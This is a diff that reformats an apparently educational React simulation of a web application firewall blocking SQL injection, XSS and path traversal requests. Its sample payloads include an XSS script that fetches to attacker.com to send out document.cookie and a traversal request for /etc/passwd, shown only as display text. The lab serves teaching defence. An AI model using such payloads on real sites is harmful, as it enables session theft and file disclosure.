@@ -3,30 +3,79 @@ import ReactFlow, { Background, useNodesState, useEdgesState } from 'reactflow';
 import 'reactflow/dist/style.css';
 import { SharedNodeTypes, SharedEdgeTypes } from '../components/flow';
 import { ClientTabs, TerminalLog } from '../components/SharedUI';
-import { Shield, ShieldAlert, ShieldCheck, Play, RotateCcw, AlertTriangle, Eye, EyeOff, Server, Terminal, Lock } from 'lucide-react';
+import {
+  Shield,
+  ShieldAlert,
+  ShieldCheck,
+  Play,
+  RotateCcw,
+  AlertTriangle,
+  Eye,
+  EyeOff,
+  Server,
+  Terminal,
+  Lock,
+} from 'lucide-react';
 
 const initialNodes = [
-  { id: 'client', type: 'client', data: { label: 'Web Client App', status: 'Idle', color: '#22d3ee' }, position: { x: 40, y: 190 } },
-  { id: 'waf', type: 'proxy', data: { label: 'Cloud WAF Shield', subLabel: 'Layer 7 Inspection', color: '#10b981', size: 100 }, position: { x: 260, y: 190 } },
-  { id: 'server', type: 'server', data: { label: 'Application Server', subLabel: 'Port 80/8080', color: '#3b82f6' }, position: { x: 500, y: 190 } }
+  {
+    id: 'client',
+    type: 'client',
+    data: { label: 'Web Client App', status: 'Idle', color: '#22d3ee' },
+    position: { x: 40, y: 190 },
+  },
+  {
+    id: 'waf',
+    type: 'proxy',
+    data: {
+      label: 'Cloud WAF Shield',
+      subLabel: 'Layer 7 Inspection',
+      color: '#10b981',
+      size: 100,
+    },
+    position: { x: 260, y: 190 },
+  },
+  {
+    id: 'server',
+    type: 'server',
+    data: { label: 'Application Server', subLabel: 'Port 80/8080', color: '#3b82f6' },
+    position: { x: 500, y: 190 },
+  },
 ];
 
 const initialEdges = [
-  { id: 'e-c-w', source: 'client', target: 'waf', type: 'packetEdge', data: { color: '#22d3ee', packets: [] } },
-  { id: 'e-w-s', source: 'waf', target: 'server', type: 'packetEdge', data: { color: '#10b981', packets: [] } }
+  {
+    id: 'e-c-w',
+    source: 'client',
+    target: 'waf',
+    type: 'packetEdge',
+    data: { color: '#22d3ee', packets: [] },
+  },
+  {
+    id: 'e-w-s',
+    source: 'waf',
+    target: 'server',
+    type: 'packetEdge',
+    data: { color: '#10b981', packets: [] },
+  },
 ];
 
 export default function WafFilteringLab() {
   const [nodes, setNodes, onNodesChange] = useNodesState(initialNodes);
   const [edges, setEdges, onEdgesChange] = useEdgesState(initialEdges);
-  
+
   const [isWafEnabled, setIsWafEnabled] = useState(true);
   const [selectedAttack, setSelectedAttack] = useState('SAFE'); // 'SAFE' | 'SQLI' | 'XSS' | 'TRAVERSAL'
   const [isRunning, setIsRunning] = useState(false);
   const [serverCompromised, setServerCompromised] = useState(false);
 
   const [logs, setLogs] = useState([
-    { id: 'init', text: "Web Application Firewall (WAF) Lab online. Configure WAF and dispatch test requests.", type: 'system', timestamp: new Date().toLocaleTimeString() }
+    {
+      id: 'init',
+      text: 'Web Application Firewall (WAF) Lab online. Configure WAF and dispatch test requests.',
+      type: 'system',
+      timestamp: new Date().toLocaleTimeString(),
+    },
   ]);
 
   const packetsRef = useRef([]);
@@ -34,11 +83,14 @@ export default function WafFilteringLab() {
   const packetIdCounter = useRef(0);
 
   const addLog = useCallback((text, type = 'info') => {
-    const timestamp = new Date().toLocaleTimeString([], { hour: '2-digit', minute: '2-digit', second: '2-digit' });
-    setLogs(prev => [
-      { id: Date.now() + Math.random().toString(), text, type, timestamp },
-      ...prev
-    ].slice(0, 50));
+    const timestamp = new Date().toLocaleTimeString([], {
+      hour: '2-digit',
+      minute: '2-digit',
+      second: '2-digit',
+    });
+    setLogs((prev) =>
+      [{ id: Date.now() + Math.random().toString(), text, type, timestamp }, ...prev].slice(0, 50)
+    );
   }, []);
 
   const animate = useCallback(() => {
@@ -46,26 +98,26 @@ export default function WafFilteringLab() {
     const activePackets = [];
 
     for (let i = 0; i < packetsRef.current.length; i++) {
-        const p = packetsRef.current[i];
-        p.progress += p.speed || 0.022;
-        
-        if (p.progress >= 1) {
-            stateChanged = true;
-            if (p.onComplete) p.onComplete();
-        } else {
-            activePackets.push(p);
-        }
+      const p = packetsRef.current[i];
+      p.progress += p.speed || 0.022;
+
+      if (p.progress >= 1) {
+        stateChanged = true;
+        if (p.onComplete) p.onComplete();
+      } else {
+        activePackets.push(p);
+      }
     }
 
     packetsRef.current = activePackets;
 
     if (activePackets.length > 0 || stateChanged) {
-        setEdges(eds => 
-            eds.map(edge => {
-                const edgePackets = activePackets.filter(p => p.edgeId === edge.id);
-                return { ...edge, data: { ...edge.data, packets: edgePackets } };
-            })
-        );
+      setEdges((eds) =>
+        eds.map((edge) => {
+          const edgePackets = activePackets.filter((p) => p.edgeId === edge.id);
+          return { ...edge, data: { ...edge.data, packets: edgePackets } };
+        })
+      );
     }
 
     requestRef.current = requestAnimationFrame(animate);
@@ -76,28 +128,33 @@ export default function WafFilteringLab() {
     return () => cancelAnimationFrame(requestRef.current);
   }, [animate]);
 
-  const pushPacket = useCallback((edgeId, color, reverse = false, onComplete = null, label = '', speed = 0.022) => {
-    packetsRef.current.push({
-      id: packetIdCounter.current++,
-      edgeId,
-      progress: 0,
-      color,
-      reverse,
-      onComplete,
-      label,
-      speed
-    });
-  }, []);
+  const pushPacket = useCallback(
+    (edgeId, color, reverse = false, onComplete = null, label = '', speed = 0.022) => {
+      packetsRef.current.push({
+        id: packetIdCounter.current++,
+        edgeId,
+        progress: 0,
+        color,
+        reverse,
+        onComplete,
+        label,
+        speed,
+      });
+    },
+    []
+  );
 
   const updateNodeData = (nodeId, newData) => {
-      setNodes(nds => nds.map(n => n.id === nodeId ? { ...n, data: { ...n.data, ...newData } } : n));
+    setNodes((nds) =>
+      nds.map((n) => (n.id === nodeId ? { ...n, data: { ...n.data, ...newData } } : n))
+    );
   };
 
   useEffect(() => {
     // Dynamic updates of node labels based on state
     updateNodeData('waf', {
       subLabel: isWafEnabled ? 'Active Filtering' : 'Bypassed (Danger)',
-      color: isWafEnabled ? '#10b981' : '#f43f5e'
+      color: isWafEnabled ? '#10b981' : '#f43f5e',
     });
   }, [isWafEnabled]);
 
@@ -108,9 +165,9 @@ export default function WafFilteringLab() {
       case 'XSS':
         return "POST /comment payload=<script>fetch('http://attacker.com/steal?cookie=' + document.cookie)</script>";
       case 'TRAVERSAL':
-        return "GET /download?file=../../../../etc/passwd";
+        return 'GET /download?file=../../../../etc/passwd';
       default:
-        return "GET /index.html HTTP/1.1";
+        return 'GET /index.html HTTP/1.1';
     }
   };
 
@@ -123,76 +180,113 @@ export default function WafFilteringLab() {
     updateNodeData('client', { status: 'Sending payload...' });
 
     // Client -> WAF
-    pushPacket('e-c-w', selectedAttack === 'SAFE' ? '#22d3ee' : '#f59e0b', false, () => {
-      updateNodeData('client', { status: 'Waiting response...' });
-      updateNodeData('waf', { status: 'Analyzing packet...' });
+    pushPacket(
+      'e-c-w',
+      selectedAttack === 'SAFE' ? '#22d3ee' : '#f59e0b',
+      false,
+      () => {
+        updateNodeData('client', { status: 'Waiting response...' });
+        updateNodeData('waf', { status: 'Analyzing packet...' });
 
-      if (isWafEnabled) {
-        setTimeout(() => {
-          if (selectedAttack !== 'SAFE') {
-            // Blocked by WAF!
-            let violationText = '';
-            if (selectedAttack === 'SQLI') violationText = 'Rule-1042 (SQL Injection Signature)';
-            if (selectedAttack === 'XSS') violationText = 'Rule-2051 (Cross-Site Scripting Tag detected)';
-            if (selectedAttack === 'TRAVERSAL') violationText = 'Rule-3008 (Directory Traversal Pattern)';
+        if (isWafEnabled) {
+          setTimeout(() => {
+            if (selectedAttack !== 'SAFE') {
+              // Blocked by WAF!
+              let violationText = '';
+              if (selectedAttack === 'SQLI') violationText = 'Rule-1042 (SQL Injection Signature)';
+              if (selectedAttack === 'XSS')
+                violationText = 'Rule-2051 (Cross-Site Scripting Tag detected)';
+              if (selectedAttack === 'TRAVERSAL')
+                violationText = 'Rule-3008 (Directory Traversal Pattern)';
 
-            addLog(`WAF VIOLATION: Attack payload matched ${violationText}. Blocking request!`, 'error');
-            updateNodeData('waf', { status: 'BLOCKED (403)' });
+              addLog(
+                `WAF VIOLATION: Attack payload matched ${violationText}. Blocking request!`,
+                'error'
+              );
+              updateNodeData('waf', { status: 'BLOCKED (403)' });
 
-            // Bounce back as failure
-            pushPacket('e-c-w', '#ef4444', true, () => {
-              updateNodeData('client', { status: 'HTTP 403 Forbidden' });
-              updateNodeData('waf', { status: 'Idle' });
-              setIsRunning(false);
-            }, '403 BLOCK', 0.025);
+              // Bounce back as failure
+              pushPacket(
+                'e-c-w',
+                '#ef4444',
+                true,
+                () => {
+                  updateNodeData('client', { status: 'HTTP 403 Forbidden' });
+                  updateNodeData('waf', { status: 'Idle' });
+                  setIsRunning(false);
+                },
+                '403 BLOCK',
+                0.025
+              );
+            } else {
+              // Passed safe request
+              addLog(
+                'WAF Check: Passed. Routing payload downstream to application layer.',
+                'success'
+              );
+              updateNodeData('waf', { status: 'Allowed OK' });
 
-          } else {
-            // Passed safe request
-            addLog("WAF Check: Passed. Routing payload downstream to application layer.", "success");
-            updateNodeData('waf', { status: 'Allowed OK' });
+              // WAF -> Server
+              pushPacket(
+                'e-w-s',
+                '#10b981',
+                false,
+                () => {
+                  updateNodeData('server', { status: 'Processing safe request...' });
+                  setTimeout(() => {
+                    updateNodeData('server', { status: 'Idle' });
+                    updateNodeData('client', { status: 'Idle' });
+                    updateNodeData('waf', { status: 'Idle' });
+                    setIsRunning(false);
+                  }, 600);
+                },
+                '200 OK',
+                0.025
+              );
+            }
+          }, 1200);
+        } else {
+          // WAF Bypassed
+          setTimeout(() => {
+            addLog('WARNING: WAF Bypassed. Direct unfiltered payload routed to server!', 'error');
+            updateNodeData('waf', { status: 'BYPASSED' });
 
             // WAF -> Server
-            pushPacket('e-w-s', '#10b981', false, () => {
-              updateNodeData('server', { status: 'Processing safe request...' });
-              setTimeout(() => {
-                updateNodeData('server', { status: 'Idle' });
-                updateNodeData('client', { status: 'Idle' });
-                updateNodeData('waf', { status: 'Idle' });
-                setIsRunning(false);
-              }, 600);
-            }, '200 OK', 0.025);
-          }
-        }, 1200);
+            pushPacket(
+              'e-w-s',
+              '#ef4444',
+              false,
+              () => {
+                if (selectedAttack !== 'SAFE') {
+                  setServerCompromised(true);
+                  addLog(
+                    `CRITICAL: Server exploited! Malicious query executed directly on system. Server compromised!`,
+                    'error'
+                  );
+                  updateNodeData('server', {
+                    status: 'COMPROMISED!',
+                    color: '#ef4444',
+                    subLabel: 'Vulnerable State',
+                  });
+                } else {
+                  updateNodeData('server', { status: 'Processing safe request...' });
+                }
 
-      } else {
-        // WAF Bypassed
-        setTimeout(() => {
-          addLog("WARNING: WAF Bypassed. Direct unfiltered payload routed to server!", "error");
-          updateNodeData('waf', { status: 'BYPASSED' });
-
-          // WAF -> Server
-          pushPacket('e-w-s', '#ef4444', false, () => {
-            if (selectedAttack !== 'SAFE') {
-              setServerCompromised(true);
-              addLog(`CRITICAL: Server exploited! Malicious query executed directly on system. Server compromised!`, "error");
-              updateNodeData('server', { 
-                status: 'COMPROMISED!',
-                color: '#ef4444',
-                subLabel: 'Vulnerable State'
-              });
-            } else {
-              updateNodeData('server', { status: 'Processing safe request...' });
-            }
-
-            setTimeout(() => {
-              updateNodeData('client', { status: 'Idle' });
-              updateNodeData('waf', { status: 'Idle' });
-              setIsRunning(false);
-            }, 1000);
-          }, 'ATTACK PAYLOAD', 0.025);
-        }, 1000);
-      }
-    }, 'GET REQ', 0.025);
+                setTimeout(() => {
+                  updateNodeData('client', { status: 'Idle' });
+                  updateNodeData('waf', { status: 'Idle' });
+                  setIsRunning(false);
+                }, 1000);
+              },
+              'ATTACK PAYLOAD',
+              0.025
+            );
+          }, 1000);
+        }
+      },
+      'GET REQ',
+      0.025
+    );
   };
 
   const handleReset = () => {
@@ -201,7 +295,12 @@ export default function WafFilteringLab() {
     setEdges(initialEdges);
     setServerCompromised(false);
     setLogs([
-      { id: 'reset', text: "WAF simulation reset. Choose scenario to simulate.", type: 'system', timestamp: new Date().toLocaleTimeString() }
+      {
+        id: 'reset',
+        text: 'WAF simulation reset. Choose scenario to simulate.',
+        type: 'system',
+        timestamp: new Date().toLocaleTimeString(),
+      },
     ]);
     setIsRunning(false);
   };
@@ -229,10 +328,16 @@ export default function WafFilteringLab() {
 
         {/* Diagnostic Visual Indicator */}
         <div className="absolute top-4 left-4 bg-[#0a0f1e]/90 border border-cyan-500/20 rounded p-3 text-xs space-y-1.5 z-10 font-mono">
-          <div className="text-cyan-400 font-bold uppercase tracking-wider text-[10px] mb-1">WAF Firewall Status</div>
+          <div className="text-cyan-400 font-bold uppercase tracking-wider text-[10px] mb-1">
+            WAF Firewall Status
+          </div>
           <div className="flex items-center gap-2">
-            <span className={`w-2.5 h-2.5 rounded-full inline-block ${isWafEnabled ? 'bg-[#10b981]' : 'bg-[#ef4444]'}`} />
-            <span className="text-slate-300">WAF: {isWafEnabled ? 'ACTIVE (Strict Filter)' : 'DISABLED (Bypassed)'}</span>
+            <span
+              className={`w-2.5 h-2.5 rounded-full inline-block ${isWafEnabled ? 'bg-[#10b981]' : 'bg-[#ef4444]'}`}
+            />
+            <span className="text-slate-300">
+              WAF: {isWafEnabled ? 'ACTIVE (Strict Filter)' : 'DISABLED (Bypassed)'}
+            </span>
           </div>
           {serverCompromised && (
             <div className="flex items-center gap-2 text-red-500 font-bold animate-bounce">
@@ -253,18 +358,25 @@ export default function WafFilteringLab() {
         </p>
 
         <p className="text-[12px] text-slate-400 mb-6 leading-relaxed">
-          Traditional packet firewalls inspect Layers 3 and 4 (IPs and Ports). However, modern web attacks target application logic inside the HTTP payload itself. A <strong>Web Application Firewall (WAF)</strong> sits at Layer 7, scanning HTTP headers, cookies, query parameters, and POST bodies against a dictionary of signatures to block SQL Injection, Cross-Site Scripting (XSS), and file path exploits before they ever reach your servers.
+          Traditional packet firewalls inspect Layers 3 and 4 (IPs and Ports). However, modern web
+          attacks target application logic inside the HTTP payload itself. A{' '}
+          <strong>Web Application Firewall (WAF)</strong> sits at Layer 7, scanning HTTP headers,
+          cookies, query parameters, and POST bodies against a dictionary of signatures to block SQL
+          Injection, Cross-Site Scripting (XSS), and file path exploits before they ever reach your
+          servers.
         </p>
 
         {/* Control Section */}
         <div className="space-y-4 mb-6">
           <div className="p-4 rounded-xl border border-slate-800 bg-slate-900/50 space-y-3">
-            <h4 className="font-bold text-xs text-white uppercase tracking-wide">1. Select Request Type</h4>
+            <h4 className="font-bold text-xs text-white uppercase tracking-wide">
+              1. Select Request Type
+            </h4>
             <div className="space-y-2">
               <ClientTabs
                 tabs={[
                   { id: 'SAFE', label: 'Safe Request' },
-                  { id: 'SQLI', label: 'SQL Injection' }
+                  { id: 'SQLI', label: 'SQL Injection' },
                 ]}
                 activeTab={selectedAttack}
                 onTabChange={(tab) => !isRunning && setSelectedAttack(tab)}
@@ -272,30 +384,38 @@ export default function WafFilteringLab() {
               <ClientTabs
                 tabs={[
                   { id: 'XSS', label: 'XSS Attack' },
-                  { id: 'TRAVERSAL', label: 'Path Traversal' }
+                  { id: 'TRAVERSAL', label: 'Path Traversal' },
                 ]}
                 activeTab={selectedAttack}
                 onTabChange={(tab) => !isRunning && setSelectedAttack(tab)}
               />
             </div>
-            
+
             <div className="bg-[#050510] p-2.5 border border-slate-800 rounded font-mono text-[10px] text-slate-400 select-none overflow-x-auto whitespace-pre">
               {getRequestPayload()}
             </div>
           </div>
 
           <div className="p-4 rounded-xl border border-slate-800 bg-slate-900/50 space-y-3">
-            <h4 className="font-bold text-xs text-white uppercase tracking-wide">2. Security Toggle</h4>
+            <h4 className="font-bold text-xs text-white uppercase tracking-wide">
+              2. Security Toggle
+            </h4>
             <div className="flex items-center justify-between bg-slate-950 p-2.5 rounded border border-slate-800">
               <div className="flex items-center gap-2">
-                {isWafEnabled ? <ShieldCheck className="text-emerald-400" size={18} /> : <ShieldAlert className="text-red-500" size={18} />}
+                {isWafEnabled ? (
+                  <ShieldCheck className="text-emerald-400" size={18} />
+                ) : (
+                  <ShieldAlert className="text-red-500" size={18} />
+                )}
                 <span className="text-xs font-mono text-slate-300">WAF Active Shielding</span>
               </div>
               <button
                 onClick={() => setIsWafEnabled(!isWafEnabled)}
                 disabled={isRunning}
                 className={`px-3 py-1 text-[10px] font-mono font-bold rounded uppercase cursor-pointer ${
-                  isWafEnabled ? 'bg-emerald-500/20 text-emerald-400 border border-emerald-500/50' : 'bg-red-500/20 text-red-500 border border-red-500/50'
+                  isWafEnabled
+                    ? 'bg-emerald-500/20 text-emerald-400 border border-emerald-500/50'
+                    : 'bg-red-500/20 text-red-500 border border-red-500/50'
                 }`}
               >
                 {isWafEnabled ? 'Enabled' : 'Bypassed'}
